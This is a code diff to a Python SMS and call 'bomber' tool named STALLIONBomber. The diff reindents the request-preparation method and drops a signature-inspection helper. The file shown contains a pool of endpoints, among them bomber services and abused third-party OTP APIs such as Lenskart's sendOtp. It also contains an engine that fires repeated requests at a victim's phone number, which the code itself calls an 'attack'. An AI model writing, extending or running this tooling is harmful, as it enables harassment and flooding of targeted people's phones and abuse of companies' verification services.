@@ -1,5 +1,4 @@
 import asyncio
-import inspect
 import aiohttp
 import io
 import logging
@@ -74,7 +73,8 @@ DEFAULT_SETTINGS = {
 # ==========================================
 # 🚀 API POOL (Add your APIs below)
 # ==========================================
-ALL_APIS =     [ {"name": "🔥 FreeFire Bomber", "url": lambda p, d: f"https://freefire-api.ct.ws/bomber4.php?phone={p}&duration={d}", "method": "GET"},
+ALL_APIS = [
+        {"name": "🔥 FreeFire Bomber", "url": lambda p, d: f"https://freefire-api.ct.ws/bomber4.php?phone={p}&duration={d}", "method": "GET"},
     {"name": "📞 Call Bomber API", "url": lambda p, d: f"https://call-bomber-50k3t8a6r-rohit-harshes-projects.vercel.app/bomb?number={p}", "method": "GET"},
     {"name": "💥 Bomberr API", "url": lambda p, d: f"https://bomberr.onrender.com/num={p}", "method": "GET"},
     {"name": "👓 Lenskart BLAST", "url": lambda p, d: "https://api-gateway.juno.lenskart.com/v3/customers/sendOtp", "method": "POST", "data": lambda p, d: f'{{"phoneCode":"+91","telephone":"{p}"}}'},
@@ -2271,37 +2271,10 @@ class Database:
         cursor.execute("SELECT * FROM api_status ORDER BY working DESC, name ASC")
         return cursor.fetchall()
 
+
 # ==========================================
 # 💣 BOMBER ENGINE
 # ==========================================
-def _invoke_api_callable(func, phone, duration):
-    """Call an API-defined callable that may accept (phone, duration),
-    (phone), or no arguments. Uses signature inspection with fallbacks."""
-    try:
-        sig = inspect.signature(func)
-        params = list(sig.parameters.values())
-        has_var_pos = any(p.kind == inspect.Parameter.VAR_POSITIONAL for p in params)
-        positional = [
-            p for p in params
-            if p.kind in (inspect.Parameter.POSITIONAL_ONLY,
-                          inspect.Parameter.POSITIONAL_OR_KEYWORD)
-        ]
-        if has_var_pos or len(positional) >= 2:
-            return func(phone, duration)
-        if len(positional) == 1:
-            return func(phone)
-        return func()
-    except (TypeError, ValueError):
-        # Fallback chain if signature inspection fails
-        try:
-            return func(phone, duration)
-        except TypeError:
-            try:
-                return func(phone)
-            except TypeError:
-                return func()
-
-
 class STALLIONBomber:
     def __init__(self):
         self.active_attacks = {}
@@ -2362,38 +2335,35 @@ class STALLIONBomber:
         return sampled[:allowed_count]
 
     def _prepare_request(self, api, phone, duration):
-    url = api["url"]
-    method = api.get("method", "GET").upper()
-    headers = dict(api.get("headers", {
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
-    }))
-    data = None
+        url = api["url"]
+        method = api.get("method", "GET").upper()
+        headers = dict(api.get("headers", {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+        }))
+        data = None
 
-    def rp(text):
-        if isinstance(text, str):
-            return text.replace("{no}", phone).replace("{cc}", "91").replace("{mobile}", phone)
-        if isinstance(text, dict):
-            return {k: rp(v) for k, v in text.items()}
-        if isinstance(text, list):
-            return [rp(item) for item in text]
-        return text
+        def rp(text):
+            if isinstance(text, str):
+                return text.replace("{no}", phone).replace("{cc}", "91").replace("{mobile}", phone)
+            if isinstance(text, dict):
+                return {k: rp(v) for k, v in text.items()}
+            if isinstance(text, list):
+                return [rp(item) for item in text]
+            return text
 
-    if callable(url):
-        url = _invoke_api_callable(url, phone, duration)
-    else:
-        url = rp(url)
+        if callable(url):
+            url = url(phone, duration)
+        else:
+            url = rp(url)
 
-    if "data" in api and callable(api["data"]):
-        data = _invoke_api_callable(api["data"], phone, duration)
-        # If a callable returned a dict (not JSON string), send as JSON
-        if isinstance(data, dict):
-            headers.setdefault("Content-Type", "application/json")
-    elif "body" in api:
-        data = rp(api["body"])
-        if isinstance(data, dict):
-            headers.setdefault("Content-Type", "application/json")
+        if "data" in api and callable(api["data"]):
+            data = api["data"](phone, duration)
+        elif "body" in api:
+            data = rp(api["body"])
+            if isinstance(data, dict):
+                headers.setdefault("Content-Type", "application/json")
 
-    return url, method, headers, data
+        return url, method, headers, data
 
     async def start_bombing(self, user_id, phone, duration, power="100"):
         if user_id in self.active_attacks:
